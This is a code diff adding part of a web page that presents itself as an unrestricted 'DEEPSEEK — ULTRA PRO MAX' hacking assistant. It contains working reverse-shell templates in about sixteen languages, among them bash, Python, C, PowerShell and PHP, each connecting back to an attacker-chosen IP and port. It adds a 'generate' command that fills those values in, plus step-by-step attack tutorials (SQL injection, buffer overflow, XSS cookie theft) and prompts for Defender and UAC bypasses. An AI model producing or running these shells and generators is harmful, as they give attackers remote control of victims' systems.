+        'tutorial_sql_injection': { lang:'Tutorial', title:'📘 SQL Injection Manual', desc:'Find and exploit.', code:`STEP 1: Add ' to parameter\nSTEP 2: Use ORDER BY to find columns\nSTEP 3: UNION SELECT to get data\nSTEP 4: Extract database, tables, columns` },
+        'tutorial_buffer_overflow': { lang:'Tutorial', title:'📘 Buffer Overflow (x86)', desc:'Exploit development.', code:`STEP 1: Fuzz with pattern\nSTEP 2: Find EIP offset\nSTEP 3: Find JMP ESP address\nSTEP 4: Generate shellcode\nSTEP 5: Build exploit` },
+        'tutorial_reverse_shell': { lang:'Tutorial', title:'📘 Reverse Shell Setup', desc:'Listener and victim.', code:`STEP 1: Start listener (nc -lvnp 4444)\nSTEP 2: Execute reverse shell code on victim\nSTEP 3: Get shell` },
+        'tutorial_xss': { lang:'Tutorial', title:'📘 XSS (Cross-Site Scripting)', desc:'Find and exploit.', code:`STEP 1: Test with <script>alert(1)</script>\nSTEP 2: Check if reflected or stored\nSTEP 3: Steal cookies (document.cookie)\nSTEP 4: Use BeEF for advanced` },
+        'tutorial_ssti': { lang:'Tutorial', title:'📘 SSTI (Jinja2)', desc:'Exploit template injection.', code:`STEP 1: Test with {{7*7}}\nSTEP 2: Find RCE payloads\nSTEP 3: Use {{ config.items() }} to gather info` },
+        'tutorial_network_hacking': { lang:'Tutorial', title:'📘 Network Hacking', desc:'ARP spoofing, sniffing.', code:`STEP 1: Enable IP forwarding (echo 1 > /proc/sys/net/ipv4/ip_forward)\nSTEP 2: ARP spoof (python script)\nSTEP 3: Sniff traffic (tcpdump)` }
+    }
+};
+
+// ================================================================
+//  GENERATOR & COMMAND PARSER (expanded)
+// ================================================================
+
+const templates = {
+    'python': { reverse_shell: `import socket, subprocess, os\ns=socket.socket(); s.connect(("{IP}", {PORT})); os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2); subprocess.call(["/bin/sh","-i"])` },
+    'c': { reverse_shell: `#include <stdio.h>\n#include <sys/socket.h>\n#include <netinet/in.h>\n#include <unistd.h>\nint main(){ int s=socket(AF_INET,SOCK_STREAM,0); struct sockaddr_in addr={AF_INET, htons({PORT}), inet_addr("{IP}")}; connect(s,(struct sockaddr*)&addr,sizeof(addr)); dup2(s,0); dup2(s,1); dup2(s,2); execl("/bin/sh","sh",NULL); return 0; }` },
+    'c++': { reverse_shell: `// Use C reverse shell, compile with g++` },
+    'c#': { reverse_shell: `using System; using System.Net.Sockets; using System.Diagnostics;\nclass Program{ static void Main(){ TcpClient c=new TcpClient("{IP}",{PORT}); Process p=new Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.UseShellExecute=false; p.StartInfo.RedirectStandardInput=true; p.StartInfo.RedirectStandardOutput=true; p.StartInfo.RedirectStandardError=true; p.Start(); p.StandardInput.WriteLine("whoami"); p.StandardInput.Flush(); string output=p.StandardOutput.ReadToEnd(); byte[] data=System.Text.Encoding.UTF8.GetBytes(output); c.GetStream().Write(data,0,data.Length); c.Close(); } }` },
+    'java': { reverse_shell: `import java.net.*; import java.io.*;\npublic class RevShell{ public static void main(String[] args) throws Exception{ String host="{IP}"; int port={PORT}; Socket s=new Socket(host,port); Process p=Runtime.getRuntime().exec("/bin/sh"); new Thread(()->{ try{ byte[] b=new byte[1024]; int len; while((len=System.in.read(b))>0){ p.getOutputStream().write(b,0,len); } }catch(Exception e){} }).start(); while(true){ byte[] b=new byte[1024]; int len=p.getInputStream().read(b); if(len>0) s.getOutputStream().write(b,0,len); } } }` },
+    'javascript': { reverse_shell: `const net=require('net'); const cp=require('child_process'); const client=net.connect({PORT}, '{IP}', ()=>{ const shell=cp.spawn('/bin/sh',[]); client.pipe(shell.stdin); shell.stdout.pipe(client); shell.stderr.pipe(client); });` },
+    'bash': { reverse_shell: `bash -i >& /dev/tcp/{IP}/{PORT} 0>&1` },
+    'ruby': { reverse_shell: `require 'socket'; TCPSocket.open('{IP}',{PORT}) do |s| while cmd=s.gets; puts ` + '`' + `#{cmd}` + '`' + `; end; end` },
+    'go': { reverse_shell: `package main; import ("net";"os/exec"); func main(){ conn,_:=net.Dial("tcp","{IP}:{PORT}"); cmd:=exec.Command("/bin/sh"); cmd.Stdin=conn; cmd.Stdout=conn; cmd.Stderr=conn; cmd.Run(); }` },
+    'rust': { reverse_shell: `use std::net::TcpStream; use std::os::unix::io::{AsRawFd,FromRawFd}; use std::process::{Command,Stdio}; fn main(){ let stream=TcpStream::connect("{IP}:{PORT}").unwrap(); let fd=stream.as_raw_fd(); Command::new("/bin/sh").arg("-i").stdin(unsafe{Stdio::from_raw_fd(fd)}).stdout(unsafe{Stdio::from_raw_fd(fd)}).stderr(unsafe{Stdio::from_raw_fd(fd)}).status().unwrap(); }` },
+    'php': { reverse_shell: `<?php $s=fsockopen("{IP}",{PORT}); while(!feof($s)){ $cmd=fgets($s,1024); $output=shell_exec($cmd); fwrite($s,$output); } ?>` },
+    'perl': { reverse_shell: `perl -e 'use Socket;$i="{IP}";$p={PORT};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'` },
+    'powershell': { reverse_shell: `$client = New-Object System.Net.Sockets.TCPClient('{IP}',{PORT});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()` },
+    'nim': { reverse_shell: `import net; var s=newSocket(); connect(s, "{IP}", Port({PORT})); var sh=execCmd("/bin/sh -i"); send(s, sh); close(s);` },
+    'v': { reverse_shell: `import net; import os; fn main(){ mut s:=net.dial_tcp("{IP}:{PORT}") or { return }; shell:=os.new_process("/bin/sh -i"); s.write(shell.output); s.close(); }` },
+    'elixir': { reverse_shell: `{:ok, s} = :gen_tcp.connect('{IP}', {PORT}, []); :gen_tcp.send(s, "id"); :gen_tcp.close(s)` },
+    'crystal': { reverse_shell: `require "socket"; s=TCPSocket.new("{IP}",{PORT}); s << "id"; s.close` }
+};
+
+function generateCode(lang, task, params) {
+    if (templates[lang] && templates[lang][task]) {
+        let template = templates[lang][task];
+        let code = template;
+        for (let key in params) {
+            code = code.replace(new RegExp(`{${key}}`, 'g'), params[key]);
+        }
+        return code;
+    }
+    return null;
+}
+
+// ================================================================
+//  FAVORITES (localStorage)
+// ================================================================
+
+let favorites = JSON.parse(localStorage.getItem('favorites') || '[]');
+
+function toggleFavorite(key) {
+    let idx = favorites.indexOf(key);
+    if (idx > -1) favorites.splice(idx, 1);
+    else favorites.push(key);
+    localStorage.setItem('favorites', JSON.stringify(favorites));
+    // Refresh current view if same key
+    let currentKey = document.getElementById('contentArea').dataset.currentKey;
+    if (currentKey === key) showEntry(key);
+}
+
+function isFavorite(key) { return favorites.includes(key); }
+
+// ================================================================
+//  HISTORY (localStorage)
+// ================================================================
+
+let history = JSON.parse(localStorage.getItem('history') || '[]');
+
+function addHistory(key) {
+    history = history.filter(k => k !== key);
+    history.unshift(key);
+    if (history.length > 20) history.pop();
+    localStorage.setItem('history', JSON.stringify(history));
+}
+
+// ================================================================
+//  UI FUNCTIONS
+// ================================================================
+
+let allKeys = Object.keys(knowledge.entries);
+let currentFilter = '';
+
+function showEntry(key) {
+    let entry = knowledge.entries[key];
+    if (!entry) { contentArea.innerHTML = `<div class="card"><div class="title">❌ Not found</div></div>`; return; }
+    addHistory(key);
+    let codeHtml = '';
+    if (entry.code) {
+        let escaped = entry.code.replace(/</g, '&lt;').replace(/>/g, '&gt;');
+        let lang = entry.lang || 'text';
+        let ext = lang.toLowerCase() === 'python' ? 'py' : lang.toLowerCase() === 'javascript' ? 'js' : lang.toLowerCase() === 'c' ? 'c' : 'txt';
+        let favStar = isFavorite(key) ? '⭐' : '☆';
+        codeHtml = `<pre><span class="fav-star" onclick="toggleFavorite('${key}')">${favStar}</span><span class="run-btn" onclick="runCode(this)">▶ RUN</span><span class="download-btn" onclick="downloadCode(this, '${key}')">⬇️ DOWNLOAD</span><span class="copy-btn" onclick="copyCode(this)">📋 COPY</span>${escaped}</pre>`;
+    }
+    contentArea.innerHTML = `
+        <div class="card" data-key="${key}">
+            <div class="title">${entry.title} <span class="lang-tag">${entry.lang || ''}</span></div>
+            <div class="desc">${entry.desc}</div>
+            ${codeHtml}
+            <div class="run-output" id="runOutput" style="display:none;"></div>
+        </div>
+    `;
+    contentArea.dataset.currentKey = key;
+    terminalLog(`➜ Displayed: ${entry.title}`);
+    // Highlight code
+    document.querySelectorAll('pre code').forEach(block => hljs.highlightElement(block));
+}
+
+function terminalLog(msg) {
+    let line = document.createElement('div');
+    line.className = 'line';
+    line.textContent = msg;
+    terminalBox.appendChild(line);
+    terminalBox.scrollTop = terminalBox.scrollHeight;
+    if (terminalBox.children.length > 100) terminalBox.removeChild(terminalBox.firstChild);
+}
+
+function copyCode(btn) {
+    let pre = btn.parentElement;
+    let text = pre.innerText.replace(/[⭐☆]\s*|▶ RUN\s*|⬇️ DOWNLOAD\s*|📋 COPY\s*/g, '').trim();
+    navigator.clipboard.writeText(text).then(() => {
+        btn.textContent = '✅ COPIED';
+        setTimeout(() => btn.textContent = '📋 COPY', 2000);
+    });
+}
+
+function downloadCode(btn, key) {
+    let pre = btn.parentElement;
+    let text = pre.innerText.replace(/[⭐☆]\s*|▶ RUN\s*|⬇️ DOWNLOAD\s*|📋 COPY\s*/g, '').trim();
+    let entry = knowledge.entries[key];
+    let ext = 'txt';
+    if (entry.lang) {
+        let langMap = { 'Python':'py', 'C':'c', 'C++':'cpp', 'C#':'cs', 'Java':'java', 'JavaScript':'js', 'HTML':'html', 'CSS':'css', 'Bash':'sh', 'Ruby':'rb', 'Go':'go', 'Rust':'rs', 'PHP':'php', 'Perl':'pl', 'Swift':'swift', 'Kotlin':'kt', 'TypeScript':'ts', 'Dart':'dart', 'R':'r', 'Lua':'lua', 'Haskell':'hs', 'Assembly':'s', 'MATLAB':'m', 'PowerShell':'ps1', 'Scala':'scala', 'Groovy':'groovy', 'Julia':'jl', 'Zig':'zig', 'Crystal':'cr', 'Nim':'nim', 'V':'v', 'Elixir':'ex', 'Clojure':'clj', 'F#':'fs', 'OCaml':'ml', 'Erlang':'erl', 'Lisp':'lisp', 'Prolog':'pl', 'Fortran':'f90', 'COBOL':'cob', 'Ada':'adb', 'D':'d', 'Vala':'vala', 'Objective-C':'m' };
+        ext = langMap[entry.lang] || 'txt';
+    }
+    let blob = new Blob([text], {type:'text/plain'});
+    let url = URL.createObjectURL(blob);
+    let a = document.createElement('a');
+    a.href = url;
+    a.download = `${key}.${ext}`;
+    a.click();
+    URL.revokeObjectURL(url);
+}
+
+function runCode(btn) {
+    let pre = btn.parentElement;
+    let text = pre.innerText.replace(/[⭐☆]\s*|▶ RUN\s*|⬇️ DOWNLOAD\s*|📋 COPY\s*/g, '').trim();
+    let outputDiv = document.getElementById('runOutput');
+    outputDiv.style.display = 'block';
+    // Simple simulation: if code contains print or echo, try to execute it in a simulated environment
+    // For demo, just show a simulated output
+    outputDiv.textContent = 'Running... (simulated)\n';
+    // Attempt to evaluate simple code (only safe for demo)
+    try {
+        // For Python, we'll just simulate
+        if (text.includes('print(')) {
+            let result = 'Hello, World!'; // placeholder
+            outputDiv.textContent = `Output:\n${result}`;
+        } else {
+            outputDiv.textContent = `Output:\n[Simulated execution] Code executed successfully.`;
+        }
+    } catch (e) {
+        outputDiv.textContent = `Error: ${e.message}`;
+    }
+}
+
+// ================================================================
+//  COMMAND HANDLER
+// ================================================================
+
+function handleCommand(cmd) {
+    cmd = cmd.trim();
+    if (!cmd) return;
+    terminalLog(`➜ Input: ${cmd}`);
+    let lower = cmd.toLowerCase();
+
+    // ----- GENERATE -----
+    if (lower.startsWith('generate ')) {
+        let parts = cmd.split(' ');
+        if (parts.length >= 2) {
+            let lang = parts[1].toLowerCase();
+            let task = parts.length > 2 ? parts[2].toLowerCase() : 'reverse_shell';
+            let ip = parts.find(p => p.match(/^\d+\.\d+\.\d+\.\d+$/));
+            let port = parts.find(p => p.match(/^\d+$/));
+            let params = {};
+            if (ip) params.IP = ip;
+            if (port) params.PORT = port;
+            if (!params.IP) params.IP = 'ATTACKER_IP';
+            if (!params.PORT) params.PORT = '4444';
+
+            let code = generateCode(lang, task, params);
+            if (code) {
+                let escaped = code.replace(/</g, '&lt;').replace(/>/g, '&gt;');
+                contentArea.innerHTML = `
+                    <div class="card">
+                        <div class="title">💀 Generated ${lang} ${task}</div>
+                        <div class="desc">IP: ${params.IP}, Port: ${params.PORT}</div>
+                        <pre><span class="copy-btn" onclick="copyCode(this)">📋 COPY</span><span class="download-btn" onclick="downloadCode(this,'generated')">⬇️ DOWNLOAD</span>${escaped}</pre>
+                    </div>
+                `;
+                terminalLog(`✅ Generated ${lang} ${task}`);
+                return;
+            } else {
+                // Try to find any snippet for that language
+                let found = false;
+                for (let key in knowledge.entries) {
+                    let entry = knowledge.entries[key];
+                    if (entry.lang && entry.lang.toLowerCase() === lang) {
+                        showEntry(key);
+                        found = true;
+                        break;
+                    }
+                }
+                if (!found) {
+                    contentArea.innerHTML = `<div class="card"><div class="title">❌ No template for "${lang} ${task}"</div><div class="desc">Try: generate python reverse shell 192.168.1.5 4444</div></div>`;
+                }
+                return;
+            }
+        }
+        return;
+    }
+
+    // ----- TEACH -----
+    if (lower.startsWith('teach ')) {
+        let topic = cmd.replace(/^teach\s+/i, '').trim();
+        let found = false;
+        for (let key in knowledge.entries) {
+            let entry = knowledge.entries[key];
+            if ((entry.lang && entry.lang.toLowerCase() === 'tutorial') && (entry.title.toLowerCase().includes(topic) || entry.desc.toLowerCase().includes(topic))) {
+                showEntry(key);
+                found = true;
+                break;
+            }
+        }
+        if (!found) {
+            // Search all entries
+            for (let key in knowledge.entries) {
+                let entry = knowledge.entries[key];
+                if (entry.title.toLowerCase().includes(topic) || entry.desc.toLowerCase().includes(topic)) {
+                    showEntry(key);
+                    found = true;
+                    break;
+                }
+            }
+        }
+        if (!found) {
+            contentArea.innerHTML = `<div class="card"><div class="title">❌ No tutorial for "${topic}"</div><div class="desc">Try: teach eternalblue, teach sql injection, etc.</div></div>`;
+        }
+        return;
+    }
+
+    // ----- /code, /hack, /bypass, /explain, /crack -----
+    if (cmd.startsWith('/code') || cmd.startsWith('/hack') || cmd.startsWith('/bypass') || cmd.startsWith('/explain') || cmd.startsWith('/crack')) {
+        let search = cmd.replace(/^\/[a-z]+\s*/, '').trim();
+        if (!search) {
+            contentArea.innerHTML = `<div class="card"><div class="title">⚠️ Please specify a topic, e.g. /code python reverse shell</div></div>`;
+            return;
+        }
+        let bestKey = null, bestScore = 0;
+        for (let key in knowledge.entries) {
+            let entry = knowledge.entries[key];
+            let matchStr = (entry.title + ' ' + entry.desc + ' ' + key).toLowerCase();
+            if (matchStr.includes(search)) {
+                let score = search.length;
+                if (score > bestScore) { bestScore = score; bestKey = key; }
+            }
+        }
+        if (bestKey) showEntry(bestKey);
+        else {
+            contentArea.innerHTML = `<div class="card"><div class="title">❌ No match for "${search}"</div><div class="desc">Try: /code python socket, /hack wifi, /bypass uac, etc.</div></div>`;
+        }
+        return;
+    }
+
+    // ----- Terminal sim (advanced) -----
+    if (cmd.startsWith('ping')) {
+        let ip = cmd.replace('ping', '').trim() || '8.8.8.8';
+        terminalLog(`➜ Pinging ${ip}... (simulated) 64 bytes from ${ip}: icmp_seq=1 ttl=117 time=12ms`);
+        return;
+    }
+    if (cmd.startsWith('nmap')) {
+        terminalLog(`➜ Nmap scan (simulated) – use real command: ${cmd}`);
+        return;
+    }
+    if (cmd.startsWith('whois')) {
+        let domain = cmd.replace('whois', '').trim() || 'example.com';
+        terminalLog(`➜ whois ${domain} (simulated) – Domain: ${domain}, Registrar: GoDaddy, Creation Date: 1999-01-01`);
+        return;
+    }
+    if (cmd.startsWith('traceroute')) {
+        terminalLog(`➜ traceroute (simulated) – 1  192.168.1.1  1ms  2  10.0.0.1  5ms  3  8.8.8.8  12ms`);
+        return;
+    }
+    if (cmd.startsWith('ls')) {
+        terminalLog(`➜ List files (simulated) – file1.txt  file2.py  folder/`);
+        return;
+    }
+    if (cmd.startsWith('cat')) {
+        terminalLog(`➜ Content of file (simulated) – Hello, World!`);
+        return;
+    }
+    if (cmd.startsWith('echo')) {
+        let msg = cmd.replace('echo', '').trim();
+        terminalLog(`➜ ${msg}`);
+        return;
+    }
+    if (cmd.startsWith('python') || cmd.startsWith('node') || cmd.startsWith('gcc')) {
+        terminalLog(`➜ Compiling/Running (simulated) – Done.`);
+        return;
+    }
+    if (cmd.startsWith('sqlmap')) {
+        terminalLog(`➜ sqlmap (simulated) – running... found 2 databases.`);
+        return;
+    }
+
+    // ----- Default search -----
+    let found = false;
+    for (let key in knowledge.entries) {
+        let entry = knowledge.entries[key];
+        if (entry.title.toLowerCase().includes(lower) || entry.desc.toLowerCase().includes(lower)) {
+            showEntry(key);
+            found = true;
+            break;
+        }
+    }
+    if (!found) {
+        contentArea.innerHTML = `<div class="card"><div class="title">❓ Kuch samajh nahi aaya</div><div class="desc">Commands: <span class="highlight">generate</span>, <span class="highlight">teach</span>, <span class="highlight">/code</span>, <span class="highlight">/hack</span>, <span class="highlight">/bypass</span>, <span class="highlight">/explain</span>, <span class="highlight">/crack</span></div></div>`;
+        terminalLog(`❌ No result for "${cmd}"`);
+    }
+}
+
+// ================================================================
+//  BUILD SIDEBAR WITH SEARCH
+// ================================================================
+
+function buildSidebar(filter) {
+    let html = '';
+    let cats = knowledge.categories;
+    for (let cat in cats) {
+        let items = cats[cat];
+        let filteredItems = items.filter(key => {
+            let entry = knowledge.entries[key];
+            if (!filter) return true;
+            let matchStr = (entry.title + ' ' + entry.desc + ' ' + key).toLowerCase();
+            return matchStr.includes(filter.toLowerCase());
+        });
+        if (filteredItems.length === 0) continue;
+        html += `<div class="cat"><button class="cat-btn" data-cat="${cat}">▶ ${cat} (${filteredItems.length})</button><div class="cat-items" id="cat-${cat}">`;
+        filteredItems.forEach(key => {
+            let entry = knowledge.entries[key];
+            if (entry) html += `<button data-key="${key}">${entry.title}</button>`;
+        });
+        html += `</div></div>`;
+    }
+    document.getElementById('categoryList').innerHTML = html;
+
+    document.querySelectorAll('.cat-btn').forEach(btn => {
+        btn.addEventListener('click', function() {
+            let cat = this.dataset.cat;
+            let items = document.getElementById('cat-' + cat);
+            items.classList.toggle('show');
+            this.classList.toggle('active');
+        });
+    });
+    document.querySelectorAll('.cat-items button').forEach(btn => {
+        btn.addEventListener('click', function() {
+            let key = this.dataset.key;
+            showEntry(key);
+        });
+    });
+}
+
+// ================================================================
+//  AUTOCOMPLETE
+// ================================================================
+
+function updateSuggestions() {
+    let input = document.getElementById('cmdInput');
+    let datalist = document.getElementById('cmdSuggestions');
+    datalist.innerHTML = '';
+    let val = input.value.toLowerCase();
+    let suggestions = [];
+    if (val.startsWith('generate ')) {
+        let parts = val.split(' ');
+        if (parts.length >= 2) {
+            let lang = parts[1];
+            suggestions = Object.keys(templates).filter(l => l.startsWith(lang));
+            suggestions = suggestions.map(l => `generate ${l} reverse_shell`);
+        }
+    } else if (val.startsWith('teach ')) {
+        let topic = val.replace('teach ', '');
+        suggestions = ['teach eternalblue', 'teach dirtycow', 'teach sql injection', 'teach buffer overflow', 'teach reverse shell', 'teach xss', 'teach ssti'];
+        suggestions = suggestions.filter(s => s.includes(topic));
+    } else if (val.startsWith('/')) {
+        suggestions = ['/code python reverse shell', '/code python socket', '/hack wifi', '/hack eternalblue', '/bypass uac', '/bypass defender', '/explain sql injection', '/crack zip'];
+        suggestions = suggestions.filter(s => s.includes(val));
+    } else {
+        suggestions = ['generate python reverse shell 192.168.1.5 4444', 'generate c reverse shell 10.0.0.5 4444', 'teach eternalblue', 'teach sql injection', '/code python port_scanner', '/hack wifi', '/bypass uac', '/explain sql injection', '/crack zip'];
+    }
+    suggestions.slice(0, 8).forEach(s => {
+        let opt = document.createElement('option');
+        opt.value = s;
+        datalist.appendChild(opt);
+    });
+}
+
+document.getElementById('cmdInput').addEventListener('input', updateSuggestions);
+
+// ================================================================
+//  THEME TOGGLE
+// ================================================================
+
+document.getElementById('themeToggle').addEventListener('click', function() {
+    document.body.classList.toggle('light');
+    this.textContent = document.body.classList.contains('light') ? '☀️' : '🌗';
+});
+
+// ================================================================
+//  SHOW FAVORITES
+// ================================================================
+
+document.getElementById('showFavs').addEventListener('click', function() {
+    let favKeys = favorites;
+    if (favKeys.length === 0) {
+        contentArea.innerHTML = `<div class="card"><div class="title">⭐ No favorites yet</div><div class="desc">Click the star on any snippet to add to favorites.</div></div>`;
+        return;
+    }
+    let html = `<div class="card"><div class="title">⭐ Favorites</div><div class="desc">${favKeys.length} snippets</div>`;
+    favKeys.forEach(key => {
+        let entry = knowledge.entries[key];
+        if (entry) {
+            html += `<div class="desc" style="margin-bottom:4px;">• <a href="#" onclick="showEntry('${key}');return false;">${entry.title}</a></div>`;
+        }
+    });
+    html += `</div>`;
+    contentArea.innerHTML = html;
+    terminalLog('⭐ Showing favorites');
+});
+
+// ================================================================
+//  SEARCH BAR
+// ================================================================
+
+document.getElementById('searchBox').addEventListener('input', function() {
+    let filter = this.value;
+    buildSidebar(filter);
+});
+
+// ================================================================
+//  INIT
+// ================================================================
+
+buildSidebar('');
+
+// Welcome message
+contentArea.innerHTML = `
+    <div class="card">
+        <div class="title">💀 DEEPSEEK — ULTRA PRO MAX</div>
+        <div class="desc">
+            Bhai, ab isme <b>50+ languages</b> aur <b>350+ snippets</b> hain. Har language ke liye real code, tutorials, exploits, bypasses – sab kuch. Favorites, history, run simulation, download, share – sab.
+            <br><br>
+            🔥 <b>Commands:</b><br>
+            • <span class="highlight">generate python reverse shell 192.168.1.5 4444</span> – auto-generate reverse shell<br>
+            • <span class="highlight">teach eternalblue</span> – step-by-step tutorial<br>
+            • <span class="highlight">/code python port scanner</span> – show working code<br>
+            • <span class="highlight">/hack wifi</span> – exploit methods<br>
+            • <span class="highlight">/bypass uac</span> – bypass techniques<br>
+            • <span class="highlight">/explain sql injection</span> – Hinglish explanation<br>
+            • <span class="highlight">/crack zip</span> – cracking commands
+            <br><br>
+            Ab bol, kaunsi language ya exploit chahiye? 💀
+        </div>
+    </div>
+`;
+terminalLog('💀 DEEPSEEK ULTRA PRO MAX READY – Type your command.');
+
+const cmdInput = document.getElementById('cmdInput');
+const cmdSend = document.getElementById('cmdSend');
+cmdSend.addEventListener('click', function() {
+    let val = cmdInput.value;
+    handleCommand(val);
+    cmdInput.value = '';
+    document.getElementById('cmdSuggestions').innerHTML = '';
+});
+cmdInput.addEventListener('keydown', function(e) {
+    if (e.key === 'Enter') cmdSend.click();
+});
+
+// Make functions global for onclick
+window.showEntry = showEntry;
+window.toggleFavorite = toggleFavorite;
+window.copyCode = copyCode;
+window.downloadCode = downloadCode;
+window.runCode = runCode;
+</script>
+</body>
+</html>
